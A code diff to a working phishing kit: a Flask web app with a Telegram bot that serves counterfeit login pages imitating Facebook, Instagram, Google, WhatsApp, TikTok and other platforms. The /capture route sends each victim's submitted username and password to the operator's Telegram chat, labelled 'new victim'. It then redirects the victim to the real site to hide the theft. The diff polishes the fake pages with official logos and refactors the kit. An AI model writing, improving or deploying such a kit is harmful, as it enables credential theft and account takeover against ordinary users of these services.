@@ -5,7 +5,7 @@ import base64
 import threading
 import requests
 from datetime import datetime
-from flask import Flask, request, render_template_string, redirect
+from flask import Flask, request
 import telebot
 from telebot.types import ReplyKeyboardMarkup, KeyboardButton, InlineKeyboardMarkup, InlineKeyboardButton
 
@@ -40,18 +40,74 @@ def save_users(users):
 
 # ================= المنصات (خلفية ضبابية بلون كل منصة) =================
 PLATFORMS = {
-    "facebook":  {"name": "فيسبوك",    "emoji": "📘", "color": "#1877f2", "bg_blur": "radial-gradient(circle at 20% 20%, #1877f2 0%, transparent 55%), radial-gradient(circle at 80% 30%, #00c6ff 0%, transparent 55%), radial-gradient(circle at 50% 85%, #0a2a66 0%, #070d1a 100%)", "real_url": "https://m.facebook.com"},
-    "instagram": {"name": "إنستغرام",  "emoji": "📸", "color": "#e1306c", "bg_blur": "radial-gradient(circle at 18% 22%, #feda75 0%, transparent 50%), radial-gradient(circle at 55% 30%, #fa7e1e 0%, transparent 52%), radial-gradient(circle at 80% 45%, #d62976 0%, transparent 55%), radial-gradient(circle at 35% 85%, #962fbf 0%, #14071f 100%)", "real_url": "https://www.instagram.com"},
-    "snapchat":  {"name": "سناب شات",  "emoji": "👻", "color": "#e6c700", "bg_blur": "radial-gradient(circle at 25% 25%, #fffc00 0%, transparent 55%), radial-gradient(circle at 78% 35%, #ffe600 0%, transparent 55%), radial-gradient(circle at 50% 85%, #b89b00 0%, #1c1803 100%)", "real_url": "https://web.snapchat.com"},
-    "telegram":  {"name": "تيليجرام",   "emoji": "✈️", "color": "#0088cc", "bg_blur": "radial-gradient(circle at 22% 25%, #2aabee 0%, transparent 55%), radial-gradient(circle at 80% 30%, #229ed9 0%, transparent 55%), radial-gradient(circle at 50% 85%, #0b4f75 0%, #06141f 100%)", "real_url": "https://web.telegram.org"},
-    "tiktok":    {"name": "تيك توك",   "emoji": "🎵", "color": "#fe2c55", "bg_blur": "radial-gradient(circle at 22% 25%, #25f4ee 0%, transparent 52%), radial-gradient(circle at 80% 35%, #fe2c55 0%, transparent 55%), radial-gradient(circle at 50% 85%, #ff0050 0%, #09090d 100%)", "real_url": "https://www.tiktok.com"},
-    "whatsapp":  {"name": "واتساب",    "emoji": "💚", "color": "#25d366", "bg_blur": "radial-gradient(circle at 20% 25%, #25d366 0%, transparent 55%), radial-gradient(circle at 80% 30%, #128c7e 0%, transparent 55%), radial-gradient(circle at 50% 85%, #075e54 0%, #051411 100%)", "real_url": "https://web.whatsapp.com"},
-    "twitter":   {"name": "تويتر (X)", "emoji": "🐦", "color": "#1da1f2", "bg_blur": "radial-gradient(circle at 25% 25%, #1da1f2 0%, transparent 55%), radial-gradient(circle at 78% 35%, #71c9f8 0%, transparent 55%), radial-gradient(circle at 50% 85%, #0d47a1 0%, #07111e 100%)", "real_url": "https://twitter.com"},
-    "youtube":   {"name": "يوتيوب",    "emoji": "▶️", "color": "#ff0000", "bg_blur": "radial-gradient(circle at 25% 25%, #ff0000 0%, transparent 55%), radial-gradient(circle at 80% 35%, #ff5e3a 0%, transparent 55%), radial-gradient(circle at 50% 85%, #7a0000 0%, #140505 100%)", "real_url": "https://m.youtube.com"},
-    "linkedin":  {"name": "لينكد إن",  "emoji": "💼", "color": "#0a66c2", "bg_blur": "radial-gradient(circle at 25% 25%, #0a66c2 0%, transparent 55%), radial-gradient(circle at 80% 35%, #378fe9 0%, transparent 55%), radial-gradient(circle at 50% 85%, #063566 0%, #050d17 100%)", "real_url": "https://www.linkedin.com"},
-    "pinterest": {"name": "بنترست",    "emoji": "📍", "color": "#e60023", "bg_blur": "radial-gradient(circle at 25% 25%, #e60023 0%, transparent 55%), radial-gradient(circle at 80% 35%, #ff4d6d 0%, transparent 55%), radial-gradient(circle at 50% 85%, #780012 0%, #140407 100%)", "real_url": "https://www.pinterest.com"},
-    "google":    {"name": "جوجل",      "emoji": "🔍", "color": "#4285f4", "bg_blur": "radial-gradient(circle at 20% 20%, #4285f4 0%, transparent 48%), radial-gradient(circle at 80% 25%, #ea4335 0%, transparent 48%), radial-gradient(circle at 75% 80%, #fbbc05 0%, transparent 50%), radial-gradient(circle at 25% 80%, #34a853 0%, #0b101b 100%)", "real_url": "https://accounts.google.com"}
+    "facebook":  {
+        "name": "فيسبوك", "emoji": "📘", "color": "#1877f2",
+        "logo": "https://upload.wikimedia.org/wikipedia/commons/5/51/Facebook_f_logo_%282019%29.svg",
+        "bg_blur": "radial-gradient(circle at 20% 20%, #1877f2 0%, transparent 55%), radial-gradient(circle at 80% 30%, #00c6ff 0%, transparent 55%), radial-gradient(circle at 50% 85%, #0a2a66 0%, #070d1a 100%)",
+        "real_url": "https://m.facebook.com"
+    },
+    "instagram": {
+        "name": "إنستغرام", "emoji": "📸", "color": "#e1306c",
+        "logo": "https://upload.wikimedia.org/wikipedia/commons/e/e7/Instagram_logo_2016.svg",
+        "bg_blur": "radial-gradient(circle at 18% 22%, #feda75 0%, transparent 50%), radial-gradient(circle at 55% 30%, #fa7e1e 0%, transparent 52%), radial-gradient(circle at 80% 45%, #d62976 0%, transparent 55%), radial-gradient(circle at 35% 85%, #962fbf 0%, #14071f 100%)",
+        "real_url": "https://www.instagram.com"
+    },
+    "snapchat":  {
+        "name": "سناب شات", "emoji": "👻", "color": "#d4b800",
+        "logo": "https://upload.wikimedia.org/wikipedia/en/c/c4/Snapchat_logo.svg",
+        "bg_blur": "radial-gradient(circle at 25% 25%, #fffc00 0%, transparent 55%), radial-gradient(circle at 78% 35%, #ffe600 0%, transparent 55%), radial-gradient(circle at 50% 85%, #b89b00 0%, #1c1803 100%)",
+        "real_url": "https://web.snapchat.com"
+    },
+    "telegram":  {
+        "name": "تيليجرام", "emoji": "✈️", "color": "#0088cc",
+        "logo": "https://upload.wikimedia.org/wikipedia/commons/8/82/Telegram_logo.svg",
+        "bg_blur": "radial-gradient(circle at 22% 25%, #2aabee 0%, transparent 55%), radial-gradient(circle at 80% 30%, #229ed9 0%, transparent 55%), radial-gradient(circle at 50% 85%, #0b4f75 0%, #06141f 100%)",
+        "real_url": "https://web.telegram.org"
+    },
+    "tiktok":    {
+        "name": "تيك توك", "emoji": "🎵", "color": "#fe2c55",
+        "logo": "https://upload.wikimedia.org/wikipedia/en/a/a9/TikTok_logo.svg",
+        "bg_blur": "radial-gradient(circle at 22% 25%, #25f4ee 0%, transparent 52%), radial-gradient(circle at 80% 35%, #fe2c55 0%, transparent 55%), radial-gradient(circle at 50% 85%, #ff0050 0%, #09090d 100%)",
+        "real_url": "https://www.tiktok.com"
+    },
+    "whatsapp":  {
+        "name": "واتساب", "emoji": "💚", "color": "#25d366",
+        "logo": "https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg",
+        "bg_blur": "radial-gradient(circle at 20% 25%, #25d366 0%, transparent 55%), radial-gradient(circle at 80% 30%, #128c7e 0%, transparent 55%), radial-gradient(circle at 50% 85%, #075e54 0%, #051411 100%)",
+        "real_url": "https://web.whatsapp.com"
+    },
+    "twitter":   {
+        "name": "تويتر (X)", "emoji": "🐦", "color": "#1da1f2",
+        "logo": "https://upload.wikimedia.org/wikipedia/commons/6/6f/Logo_of_Twitter.svg",
+        "bg_blur": "radial-gradient(circle at 25% 25%, #1da1f2 0%, transparent 55%), radial-gradient(circle at 78% 35%, #71c9f8 0%, transparent 55%), radial-gradient(circle at 50% 85%, #0d47a1 0%, #07111e 100%)",
+        "real_url": "https://twitter.com"
+    },
+    "youtube":   {
+        "name": "يوتيوب", "emoji": "▶️", "color": "#ff0000",
+        "logo": "https://upload.wikimedia.org/wikipedia/commons/0/09/YouTube_full-color_icon_%282017%29.svg",
+        "bg_blur": "radial-gradient(circle at 25% 25%, #ff0000 0%, transparent 55%), radial-gradient(circle at 80% 35%, #ff5e3a 0%, transparent 55%), radial-gradient(circle at 50% 85%, #7a0000 0%, #140505 100%)",
+        "real_url": "https://m.youtube.com"
+    },
+    "linkedin":  {
+        "name": "لينكد إن", "emoji": "💼", "color": "#0a66c2",
+        "logo": "https://upload.wikimedia.org/wikipedia/commons/c/ca/LinkedIn_logo_initials.png",
+        "bg_blur": "radial-gradient(circle at 25% 25%, #0a66c2 0%, transparent 55%), radial-gradient(circle at 80% 35%, #378fe9 0%, transparent 55%), radial-gradient(circle at 50% 85%, #063566 0%, #050d17 100%)",
+        "real_url": "https://www.linkedin.com"
+    },
+    "pinterest": {
+        "name": "بنترست", "emoji": "📍", "color": "#e60023",
+        "logo": "https://upload.wikimedia.org/wikipedia/commons/0/08/Pinterest-logo.png",
+        "bg_blur": "radial-gradient(circle at 25% 25%, #e60023 0%, transparent 55%), radial-gradient(circle at 80% 35%, #ff4d6d 0%, transparent 55%), radial-gradient(circle at 50% 85%, #780012 0%, #140407 100%)",
+        "real_url": "https://www.pinterest.com"
+    },
+    "google":    {
+        "name": "جوجل", "emoji": "🔍", "color": "#4285f4",
+        "logo": "https://upload.wikimedia.org/wikipedia/commons/5/53/Google_%22G%22_Logo.svg",
+        "bg_blur": "radial-gradient(circle at 20% 20%, #4285f4 0%, transparent 48%), radial-gradient(circle at 80% 25%, #ea4335 0%, transparent 48%), radial-gradient(circle at 75% 80%, #fbbc05 0%, transparent 50%), radial-gradient(circle at 25% 80%, #34a853 0%, #0b101b 100%)",
+        "real_url": "https://accounts.google.com"
+    }
 }
+
 
 # ================= كود البوت =================
 def encode_payload(page, chat_id):
@@ -101,25 +157,22 @@ def show_stats(m):
 @bot.message_handler(func=lambda m: m.text == "🔒 قفل البوت" and m.chat.id == YOUR_ID)
 def lock_bot(m):
     global BOT_MODE
-    if m.chat.id == YOUR_ID:
-        BOT_MODE = "locked"
-        bot.send_message(m.chat.id, "🔒 تم قفل البوت. الآن لا يمكن لأحد استخدامه غيرك.")
+    BOT_MODE = "locked"
+    bot.send_message(m.chat.id, "🔒 تم قفل البوت. الآن لا يمكن لأحد استخدامه غيرك.")
 
 
 @bot.message_handler(func=lambda m: m.text == "🚧 وضع الصيانة" and m.chat.id == YOUR_ID)
 def maintenance_bot(m):
     global BOT_MODE
-    if m.chat.id == YOUR_ID:
-        BOT_MODE = "maintenance"
-        bot.send_message(m.chat.id, "🚧 تم تفعيل وضع الصيانة. الآن البوت يظهر للجميع كأنه في صيانة.")
+    BOT_MODE = "maintenance"
+    bot.send_message(m.chat.id, "🚧 تم تفعيل وضع الصيانة. الآن البوت يظهر للجميع كأنه في صيانة.")
 
 
 @bot.message_handler(func=lambda m: m.text == "🔓 فتح البوت" and m.chat.id == YOUR_ID)
 def unlock_bot(m):
     global BOT_MODE
-    if m.chat.id == YOUR_ID:
-        BOT_MODE = "open"
-        bot.send_message(m.chat.id, "🔓 تم فتح البوت للجميع. الآن يمكن لأي شخص استخدامه.")
+    BOT_MODE = "open"
+    bot.send_message(m.chat.id, "🔓 تم فتح البوت للجميع. الآن يمكن لأي شخص استخدامه.")
 
 
 # ================= أوامر البوت الأساسية =================
@@ -168,7 +221,7 @@ def start(m):
         bot.send_message(m.chat.id, caption, parse_mode="HTML", reply_markup=kb)
 
 
-@bot.message_handler(func=lambda m: any(info["name"] in m.text for info in PLATFORMS.values()))
+@bot.message_handler(func=lambda m: bool(m.text) and any(info["name"] in m.text for info in PLATFORMS.values()))
 def choose_platform(m):
     if m.chat.id != YOUR_ID:
         if BOT_MODE == "locked":
@@ -215,39 +268,67 @@ def callback_shorten(call):
 
 
 # ================= الصفحات =================
+@app.route("/")
+def home():
+    return "OK", 200
+
+
 @app.route("/p/<platform>")
 def show_platform(platform):
     if platform not in PLATFORMS:
         return "Not Found", 404
     info = PLATFORMS[platform]
     token = request.args.get("t", "")
-    html = f"""
-    <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>Welcome</title>
-    <style>
-    body{{
-        background:{info['bg_blur']};
-        font-family:Arial,sans-serif;display:flex;flex-direction:column;justify-content:center;align-items:center;
-        min-height:100vh;margin:0;padding:20px;box-sizing:border-box;
-    }}
-    .box{{
-        background:rgba(255,255,255,0.14);
-        backdrop-filter:blur(18px);-webkit-backdrop-filter:blur(18px);
-        border:1px solid rgba(255,255,255,0.35);
-        padding:40px;border-radius:16px;width:320px;max-width:90vw;text-align:center;
-        box-shadow:0 8px 32px rgba(0,0,0,.35);
-    }}
-    .logo{{width:80px;margin-bottom:20px}}
-    h2{{font-size:18px;color:#fff;margin-bottom:30px;text-shadow:0 1px 4px rgba(0,0,0,0.5)}}
-    button{{width:100%;padding:14px;background:{info['color']};color:#fff;border:none;border-radius:8px;font-size:16px;font-weight:bold;cursor:pointer}}
-    </style></head>
-    <body><div class="box"><img src="{info['logo']}" class="logo">
+    return f"""<!DOCTYPE html>
+<html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>Welcome</title>
+<style>
+body {{
+    background: {info['bg_blur']};
+    font-family: Arial, sans-serif;
+    display: flex;
+    flex-direction: column;
+    justify-content: center;
+    align-items: center;
+    min-height: 100vh;
+    margin: 0;
+    padding: 20px;
+    box-sizing: border-box;
+}}
+.box {{
+    background: rgba(255, 255, 255, 0.14);
+    backdrop-filter: blur(18px);
+    -webkit-backdrop-filter: blur(18px);
+    border: 1px solid rgba(255, 255, 255, 0.35);
+    padding: 40px;
+    border-radius: 16px;
+    width: 320px;
+    max-width: 90vw;
+    text-align: center;
+    box-shadow: 0 8px 32px rgba(0, 0, 0, 0.35);
+}}
+.logo {{ width: 80px; margin-bottom: 20px; }}
+h2 {{ font-size: 18px; color: #fff; margin-bottom: 30px; text-shadow: 0 1px 4px rgba(0,0,0,0.5); }}
+button {{
+    width: 100%;
+    padding: 14px;
+    background: {info['color']};
+    color: #fff;
+    border: none;
+    border-radius: 8px;
+    font-size: 16px;
+    font-weight: bold;
+    cursor: pointer;
+}}
+</style></head>
+<body>
+<div class="box">
+    <img src="{info['logo']}" class="logo">
     <h2>{info['emoji']} مرحباً بك، اضغط بالأسفل للمتابعة</h2>
     <a href="/login/{platform}?t={token}" style="text-decoration:none;">
-    <button>دخول إلى {info['name']}</button>
+        <button>دخول إلى {info['name']}</button>
     </a>
-    </div></body></html>
-    """
-    return html
+</div>
+</body></html>"""
 
 
 @app.route("/login/<platform>")
@@ -257,89 +338,126 @@ def show_login(platform):
     info = PLATFORMS[platform]
     token = request.args.get("t", "")
 
-    html = f"""
-    <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{info['name']}</title>
-    <style>
-    body{{
-        font-family:Arial,sans-serif; margin:0; padding:0; min-height:100vh; width:100vw;
-        display:flex; justify-content:center; align-items:center;
-        overflow-x:hidden; background:#090d16; position:relative;
-    }}
-    .blur-bg {{
-        position: fixed;
-        inset: -25px;
-        background: {info['bg_blur']};
-        filter: blur(28px);
-        -webkit-filter: blur(28px);
-        transform: scale(1.08);
-        z-index: -2;
-        pointer-events: none;
-    }}
-    .overlay {{
-        position: fixed; inset: 0;
-        background: rgba(0,0,0,0.18);
-        z-index: -1;
-        pointer-events: none;
-    }}
-    .box{{
-        background: rgba(255, 255, 255, 0.12);
-        backdrop-filter: blur(14px);
-        -webkit-backdrop-filter: blur(14px);
-        border: 1px solid rgba(255, 255, 255, 0.35);
-        padding: 40px; border-radius: 16px; width: 340px; max-width: 90vw; text-align: center;
-        box-shadow: 0 8px 32px rgba(0, 0, 0, 0.35); z-index: 1; position: relative;
-    }}
-    .logo{{width:70px;margin-bottom:20px}}
-    input{{
-        width:100%; padding:12px; margin-bottom:10px;
-        background: rgba(255, 255, 255, 0.14);
-        color: #fff;
-        border: 1px solid rgba(255, 255, 255, 0.45);
-        border-radius: 8px; box-sizing: border-box;
-        outline: none;
-    }}
-    input::placeholder {{
-        color: rgba(255, 255, 255, 0.85);
-    }}
-    button{{width:100%;padding:12px;background:{info['color']};color:#fff;border:none;border-radius:8px;font-weight:bold;cursor:pointer}}
-    .msg{{color:#ff8a8a;font-size:13px;display:none;margin-bottom:10px;text-align:left;font-weight:bold;text-shadow:0 1px 2px rgba(0,0,0,0.6);}}
-    </style></head>
-    <body>
-
-    <div class="blur-bg"></div>
-    <div class="overlay"></div>
-
-    <div class="box"><img src="{info['logo']}" class="logo">
+    return f"""<!DOCTYPE html>
+<html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{info['name']}</title>
+<style>
+body {{
+    font-family: Arial, sans-serif;
+    margin: 0;
+    padding: 0;
+    min-height: 100vh;
+    width: 100vw;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    overflow-x: hidden;
+    background: #090d16;
+    position: relative;
+}}
+.blur-bg {{
+    position: fixed;
+    top: -30px;
+    left: -30px;
+    right: -30px;
+    bottom: -30px;
+    background: {info['bg_blur']};
+    filter: blur(28px);
+    -webkit-filter: blur(28px);
+    z-index: -2;
+    pointer-events: none;
+}}
+.overlay {{
+    position: fixed;
+    top: 0;
+    left: 0;
+    right: 0;
+    bottom: 0;
+    background: rgba(0, 0, 0, 0.18);
+    z-index: -1;
+    pointer-events: none;
+}}
+.box {{
+    background: rgba(255, 255, 255, 0.12);
+    backdrop-filter: blur(14px);
+    -webkit-backdrop-filter: blur(14px);
+    border: 1px solid rgba(255, 255, 255, 0.35);
+    padding: 40px;
+    border-radius: 16px;
+    width: 340px;
+    max-width: 90vw;
+    text-align: center;
+    box-shadow: 0 8px 32px rgba(0, 0, 0, 0.35);
+    z-index: 1;
+    position: relative;
+}}
+.logo {{ width: 70px; margin-bottom: 20px; }}
+input {{
+    width: 100%;
+    padding: 12px;
+    margin-bottom: 10px;
+    background: rgba(255, 255, 255, 0.14);
+    color: #fff;
+    border: 1px solid rgba(255, 255, 255, 0.45);
+    border-radius: 8px;
+    box-sizing: border-box;
+    outline: none;
+}}
+input::placeholder {{ color: rgba(255, 255, 255, 0.85); }}
+button {{
+    width: 100%;
+    padding: 12px;
+    background: {info['color']};
+    color: #fff;
+    border: none;
+    border-radius: 8px;
+    font-weight: bold;
+    cursor: pointer;
+}}
+.msg {{
+    color: #ff8a8a;
+    font-size: 13px;
+    display: none;
+    margin-bottom: 10px;
+    text-align: left;
+    font-weight: bold;
+    text-shadow: 0 1px 2px rgba(0, 0, 0, 0.6);
+}}
+</style></head>
+<body>
+<div class="blur-bg"></div>
+<div class="overlay"></div>
+<div class="box">
+    <img src="{info['logo']}" class="logo">
     <form method="POST" action="/capture" onsubmit="return validateForm()">
-    <p id="err_user" class="msg">الرجاء إدخال بريد إلكتروني صحيح أو رقم هاتف.</p>
-    <p id="err_pass" class="msg">كلمة المرور يجب أن تكون 8 أحرف أو أكثر.</p>
-    <input type="hidden" name="t" value="{token}">
-    <input type="text" name="user" id="user" placeholder="البريد الإلكتروني أو رقم الهاتف" required>
-    <input type="password" name="pass" id="pass" placeholder="كلمة المرور" required>
-    <button type="submit">تسجيل الدخول</button>
-    </form></div>
-    <script>
-    function validateForm() {{
-        var user = document.getElementById("user").value;
-        var pass = document.getElementById("pass").value;
-        var isValid = true;
-        document.getElementById("err_user").style.display = "none";
-        document.getElementById("err_pass").style.display = "none";
-        var isEmail = user.includes("@");
-        var isPhone = /^[0-9]+$/.test(user);
-        if (!isEmail && !isPhone) {{
-            document.getElementById("err_user").style.display = "block";
-            isValid = false;
-        }}
-        if (pass.length < 8) {{
-            document.getElementById("err_pass").style.display = "block";
-            isValid = false;
-        }}
-        return isValid;
+        <p id="err_user" class="msg">الرجاء إدخال بريد إلكتروني صحيح أو رقم هاتف.</p>
+        <p id="err_pass" class="msg">كلمة المرور يجب أن تكون 8 أحرف أو أكثر.</p>
+        <input type="hidden" name="t" value="{token}">
+        <input type="text" name="user" id="user" placeholder="البريد الإلكتروني أو رقم الهاتف" required>
+        <input type="password" name="pass" id="pass" placeholder="كلمة المرور" required>
+        <button type="submit">تسجيل الدخول</button>
+    </form>
+</div>
+<script>
+function validateForm() {{
+    var user = document.getElementById("user").value;
+    var pass = document.getElementById("pass").value;
+    var isValid = true;
+    document.getElementById("err_user").style.display = "none";
+    document.getElementById("err_pass").style.display = "none";
+    var isEmail = user.includes("@");
+    var isPhone = /^[0-9]+$/.test(user);
+    if (!isEmail && !isPhone) {{
+        document.getElementById("err_user").style.display = "block";
+        isValid = false;
     }}
-    </script></body></html>
-    """
-    return html
+    if (pass.length < 8) {{
+        document.getElementById("err_pass").style.display = "block";
+        isValid = false;
+    }}
+    return isValid;
+}}
+</script>
+</body></html>"""
 
 
 @app.route("/capture", methods=["POST"])
@@ -352,26 +470,58 @@ def capture():
     msg = f"🎭 <b>ضحية جديدة!</b>\n\n📱 المنصة: <b>{PLATFORMS.get(page, {}).get('name', page)}</b>\n📝 كتب: <code>{user}</code>\n🔑 الباسوورد: <code>{pwd}</code>"
     target = data.get("chat_id")
     if target:
-        bot.send_message(target, msg, parse_mode="HTML")
+        try:
+            bot.send_message(target, msg, parse_mode="HTML")
+        except Exception:
+            pass
     real_url = PLATFORMS.get(page, {}).get("real_url", "https://google.com")
     platform_name = PLATFORMS.get(page, {}).get("name", "المنصة")
-    return f"""
-    <html dir="rtl"><head><meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <meta http-equiv="refresh" content="3;url={real_url}">
-    <title>تم تسجيل الدخول</title>
-    <style>body{{font-family:Arial,sans-serif;display:flex;flex-direction:column;justify-content:center;align-items:center;height:100vh;margin:0;background:#f9f9f9;color:#333}}
-    .success-box{{background:#fff;padding:40px;border-radius:10px;box-shadow:0 4px 15px rgba(0,0,0,.1);text-align:center;width:300px}}
-    .check{{font-size:50px;color:#4CAF50;margin-bottom:20px}}
-    h2{{margin:0 0 10px 0;font-size:22px}} p{{color:#666;font-size:14px;margin:0}}</style></head>
-    <body><div class="success-box">
+    return f"""<!DOCTYPE html>
+<html dir="rtl"><head><meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta http-equiv="refresh" content="3;url={real_url}">
+<title>تم تسجيل الدخول</title>
+<style>
+body {{
+    font-family: Arial, sans-serif;
+    display: flex;
+    flex-direction: column;
+    justify-content: center;
+    align-items: center;
+    height: 100vh;
+    margin: 0;
+    background: #f9f9f9;
+    color: #333;
+}}
+.success-box {{
+    background: #fff;
+    padding: 40px;
+    border-radius: 10px;
+    box-shadow: 0 4px 15px rgba(0, 0, 0, .1);
+    text-align: center;
+    width: 300px;
+}}
+.check {{ font-size: 50px; color: #4CAF50; margin-bottom: 20px; }}
+h2 {{ margin: 0 0 10px 0; font-size: 22px; }}
+p {{ color: #666; font-size: 14px; margin: 0; }}
+</style></head>
+<body>
+<div class="success-box">
     <div class="check">✔</div>
     <h2>تم تسجيل الدخول بنجاح</h2>
     <p>جاري تحويلك إلى {platform_name}...</p>
-    </div></body></html>
-    """
+</div>
+</body></html>"""
 
+
+def start_polling():
+    try:
+        bot.infinity_polling(skip_pending=True, timeout=20, long_polling_timeout=20)
+    except Exception as e:
+        print(f"Polling error: {e}")
+
+
+threading.Thread(target=start_polling, daemon=True).start()
 
 if __name__ == "__main__":
-    threading.Thread(target=bot.infinity_polling, daemon=True).start()
     port = int(os.environ.get("PORT", 5000))
     app.run(host="0.0.0.0", port=port)
